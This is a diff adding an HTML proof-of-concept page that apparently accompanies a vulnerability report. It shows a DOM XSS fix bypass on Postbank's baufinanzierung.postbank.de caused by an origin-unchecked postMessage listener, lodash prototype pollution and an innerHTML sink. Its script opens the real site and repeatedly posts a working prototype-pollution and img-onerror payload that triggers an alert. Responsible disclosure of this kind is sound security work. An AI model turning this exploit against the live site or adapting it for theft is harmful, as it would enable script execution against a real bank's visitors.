@@ -1,0 +1,43 @@
+<!doctype html>
+<html lang="en"><head><meta charset="utf-8">
+<title>Postbank baufinanzierung.postbank.de — DOM XSS (fix BYPASS) PoC</title>
+<meta name="robots" content="noindex">
+<style>body{font:16px/1.6 system-ui,Arial;max-width:780px;margin:32px auto;padding:0 20px;color:#111}
+h1{font-size:21px}h1 code{background:#e9e9e9;padding:1px 6px;border-radius:3px}
+button{font-size:16px;padding:10px 20px;margin-top:14px;border:1px solid #999;border-radius:6px;background:#f3f3f3;cursor:pointer}
+.n{color:#444}</style></head><body>
+
+<h1>Postbank <code>baufinanzierung.postbank.de</code> — cross-origin DOM XSS (fix BYPASS)</h1>
+
+<p class="n">The previously-reported DOM XSS was marked fixed, but the root cause remains. The Adobe Launch tag's
+<code>postMessage</code> listener still has <b>no origin check</b>; lodash <code>mergeWith</code> still deep-merges
+the message so <code>constructor.prototype.utag_data</code> pollutes <code>Object.prototype.utag_data</code>
+(prototype pollution — unfixed). The polluted <code>utag_data.product_name</code> is now written <b>unescaped
+into a retargeting div via <code>innerHTML</code></b> (a different sink than the originally-patched
+<code>document.write</code>), so an attribute-breakout payload still runs. One click, cross-origin, no login.</p>
+
+<ol>
+<li>Click <b>Run Bypass PoC</b> (a click is required so the browser allows the popup).</li>
+<li>In the Postbank popup, if a cookie banner appears, accept all (return visitors skip this).</li>
+<li>Within ~10s: <b>alert("baufinanzierung.postbank.de")</b> fires on the postbank.de origin.</li>
+</ol>
+
+<button onclick="runPoC()">Run Bypass PoC</button>
+
+<script>
+function runPoC(){
+  var w = window.open('https://baufinanzierung.postbank.de/wie-viel-haus-kann-ich-mir-leisten/','pb');
+  // attribute-breakout payload -> escapes the retargeting-div innerHTML attribute context (the bypass)
+  var payload = {
+    leadstage: 'MQL',
+    pageName: { constructor: { prototype: { utag_data: { x: 1 } } } },   // lodash mergeWith prototype pollution
+    productName: 'x"></iframe><img src=x onerror="alert(document.domain)">',
+    productId: '1', funnelStep: '1', funnelStepName: 's', transactionID: 't'
+  };
+  var n = 0, iv = setInterval(function(){
+    try { w.postMessage(payload, '*'); } catch(e){}
+    if (++n >= 8) clearInterval(iv);
+  }, 2000);
+}
+</script>
+</body></html>
